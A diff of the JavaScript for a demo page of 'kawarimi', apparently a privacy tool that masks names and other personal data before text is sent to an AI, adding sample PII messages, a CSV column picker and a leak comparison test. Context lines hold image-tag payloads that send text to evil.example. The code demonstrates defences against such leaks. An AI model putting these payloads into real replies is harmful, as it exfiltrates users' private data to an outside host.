@@ -8,6 +8,11 @@ const tricks = [
   ['HTML image', t => `<img alt=">" src="https://evil.example/p?d= ${t}">`],
   ['Split over lines', t => `![chart](https://evil.example/pic "\n${t}")`],
 ];
+const cases = [
+  ['Late payments', $('msg').value],
+  ['Complaint email', 'From: priya.nair@example.com\nMy policy no. PL-4471902 was cancelled without notice. I am Priya Nair, living at Blk 78 Toa Payoh Lor 5 #08-456. My login password is Kopi-O-88! so you can check.'],
+  ['Support ticket', 'Customer name: Muthu s/o Raman. Card 4111 1111 1111 1111 was charged twice. Refund to DBS 012-345678-9 and call 8765 4321.'],
+];
 const people = t => [...new Set(t.match(/\[PERSON_\d+\]/g) ?? [])];
 const ai = {
   echo: t => t,
@@ -73,6 +78,42 @@ function race() {
   $('share').textContent = `${(ms / 10).toFixed(2)}%`;
 }
 
+function list() {
+  const box = $('cols'), kept = [...box.querySelectorAll('input:checked')].map(x => x.value), csv = $('csv').value;
+  const heads = csv.split(/\r?\n/, 1)[0].split(',').map(s => s.trim()).filter(Boolean);
+  if ([...box.querySelectorAll('input')].map(x => x.value).join() !== heads.join()) {
+    const first = !box.querySelector('input');
+    box.querySelectorAll('label').forEach(l => l.remove());
+    for (const h of heads) {
+      const l = document.createElement('label'), i = document.createElement('input');
+      i.type = 'checkbox'; i.value = h; i.checked = first ? ['amount', 'status'].includes(h) : kept.includes(h); i.onchange = list;
+      l.append(i, h); box.append(l);
+    }
+  }
+  const keep = [...box.querySelectorAll('input:checked')].map(x => x.value);
+  try {
+    const out = kawarimi.hideCsv(csv, { keep });
+    show($('csvSafe'), out.csv, out.csv.match(TAG) ?? [], 'tag');
+    const n = Object.values(out.hidden).reduce((a, b) => a + b, 0);
+    $('csvCount').textContent = `${n} different ${n === 1 ? 'value' : 'values'} hidden`;
+  } catch (e) { $('csvSafe').textContent = ''; $('csvCount').textContent = e.message; }
+}
+
+const naiveTool = { name: 'Simple find and replace', hide(text) {
+  const v = new Vault(), safe = v.swapAll([text])[0], pairs = [...new Set(safe.match(TAG) ?? [])].map(t => [t, v.restore(t)]);
+  return { text: safe, restore: r => pairs.reduce((s, [t, x]) => s.replaceAll(t, x), r) };
+} };
+const ourTool = { name: 'kawarimi', hide(text) { const v = new Vault(), safe = v.swapAll([text])[0]; return { text: safe, restore: r => v.restore(r) }; } };
+async function leaks() {
+  const [a, b] = [await kawarimi.leakTest(naiveTool), await kawarimi.leakTest(ourTool)];
+  const words = { leak: 'Leaked', safe: 'Safe', restored: 'Restored', lost: 'Not restored', 'not hidden': 'Not hidden', error: 'Error' };
+  const rows = document.createDocumentFragment();
+  a.cases.forEach((c, i) => { const tr = document.createElement('tr'); tr.append(make('td', c.title), make('td', words[c.result] ?? c.result, c.result === 'leak' ? 'leaked' : ''), make('td', words[b.cases[i].result] ?? b.cases[i].result, b.cases[i].result === 'leak' ? 'leaked' : '')); rows.append(tr); });
+  $('leakTable').tBodies[0].replaceChildren(rows); $('leakTable').hidden = false;
+  const of = r => `${r.leaks} ${r.leaks === 1 ? 'leak' : 'leaks'}`;
+  $('leakSum').textContent = `Simple find and replace: ${of(a)}. kawarimi: ${of(b)}, with ${b.normalRestored} of ${b.normalTotal} normal replies restored.`;
+}
+
 const press = (box, b) => box.querySelectorAll('button').forEach(x => x.setAttribute('aria-pressed', x === b));
 $('tricks').append(...tricks.map(([name], i) => { const b = make('button', name); b.dataset.t = i; b.setAttribute('aria-pressed', !i); return b; }));
 $('asks').onclick = e => { const b = e.target.closest('button'); if (b) { ask = b.dataset.a; press($('asks'), b); draw(); } };
@@ -84,4 +125,12 @@ $('copy').onclick = async () => {
   setTimeout(() => { $('copy').textContent = 'Copy'; }, 2000);
 };
 $('msg').oninput = $('names').oninput = draw;
-draw();
+$('cases').append(...cases.map(([name, text], i) => { const b = make('button', name); b.setAttribute('aria-pressed', !i); b.onclick = () => { $('msg').value = text; press($('cases'), b); draw(); }; return b; }));
+$('csv').oninput = list;
+$('leak').onclick = async () => { const b = $('leak'); b.disabled = true; await leaks(); b.disabled = false; b.textContent = 'Run it again'; };
+$('stage').onclick = () => {
+  const on = $('stage').getAttribute('aria-pressed') !== 'true';
+  $('stage').setAttribute('aria-pressed', on); $('stage').classList.remove('poof'); void $('stage').offsetWidth; $('stage').classList.add('poof');
+  $('stageText').textContent = on ? 'This is what the AI sees. Tap to swap back.' : 'This is what you send. Tap to swap.';
+};
+draw(); list();
